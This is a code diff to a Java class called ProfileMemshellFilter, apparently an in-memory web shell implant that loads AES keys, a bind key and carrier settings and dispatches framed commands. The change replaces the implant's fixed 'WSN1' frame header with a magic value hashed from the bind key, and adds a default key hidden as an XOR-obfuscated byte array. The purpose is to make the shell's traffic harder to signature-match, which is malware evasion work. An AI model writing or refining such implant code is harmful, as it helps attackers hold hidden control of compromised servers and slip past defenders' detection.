@@ -18,6 +18,7 @@ public class ProfileMemshellFilter implements java.lang.reflect.InvocationHandle
     private static byte[] KEY_AES256 = new byte[0];
     private static byte[] KEY_AES256_IV = new byte[0];
     private static String BIND_KEY = "";
+    private static byte[] FRAME_MAGIC = new byte[0];
 
     private String carrierKind = "raw";
     private String carrierName = "";
@@ -48,6 +49,7 @@ public class ProfileMemshellFilter implements java.lang.reflect.InvocationHandle
         KEY_AES256 = decodeB64(spec.get("keyAes256B64"));
         KEY_AES256_IV = decodeB64(spec.get("keyAes256IvB64"));
         BIND_KEY = str(spec.get("bindKey"));
+        FRAME_MAGIC = computeMagic(BIND_KEY);
         carrierKind = str(spec.get("carrierKind"));
         carrierName = str(spec.get("carrierName"));
         carrierPre = decodeB64(spec.get("carrierPreB64"));
@@ -132,11 +134,52 @@ public class ProfileMemshellFilter implements java.lang.reflect.InvocationHandle
         }
     }
 
+    private static byte[] computeMagic(String key) {
+        String k = key;
+        if (k == null || k.length() == 0) {
+            byte[] fb = new byte[] {45, 41, 52, 63, 34, 46, 119, 56, 51, 52, 62, 119, 49, 63, 35, 123};
+            for (int i = 0; i < fb.length; i++) {
+                fb[i] = (byte) (fb[i] ^ 0x5a);
+            }
+            try {
+                k = new String(fb, "UTF-8");
+            } catch (Throwable t) {
+                k = new String(fb);
+            }
+        }
+        byte[] bytes;
+        try {
+            bytes = k.getBytes("UTF-8");
+        } catch (Throwable t) {
+            bytes = k.getBytes();
+        }
+        int h = 0x811c9dc5;
+        for (int i = 0; i < bytes.length; i++) {
+            h ^= (bytes[i] & 0xff);
+            h *= 16777619;
+        }
+        h ^= h >>> 16;
+        if (h == 0) {
+            h = 0x5A17C3E9;
+        }
+        return new byte[] {(byte) (h >>> 24), (byte) (h >>> 16), (byte) (h >>> 8), (byte) h};
+    }
+
+    private static boolean hasMagic(byte[] data, byte[] magic) {
+        if (magic == null || magic.length != 4 || data == null || data.length < 8) {
+            return false;
+        }
+        return (data[0] & 0xff) == (magic[0] & 0xff)
+                && (data[1] & 0xff) == (magic[1] & 0xff)
+                && (data[2] & 0xff) == (magic[2] & 0xff)
+                && (data[3] & 0xff) == (magic[3] & 0xff);
+    }
+
     private static byte[] dispatchFrame(byte[] data) throws Throwable {
         if (data == null || data.length == 0) {
             return null;
         }
-        if (data.length >= 8 && data[0] == 0x57 && data[1] == 0x53 && data[2] == 0x4E && data[3] == 0x31) {
+        if (hasMagic(data, FRAME_MAGIC)) {
             java.io.DataInputStream in = new java.io.DataInputStream(new java.io.ByteArrayInputStream(data));
             in.readInt();
             int n = in.readInt();
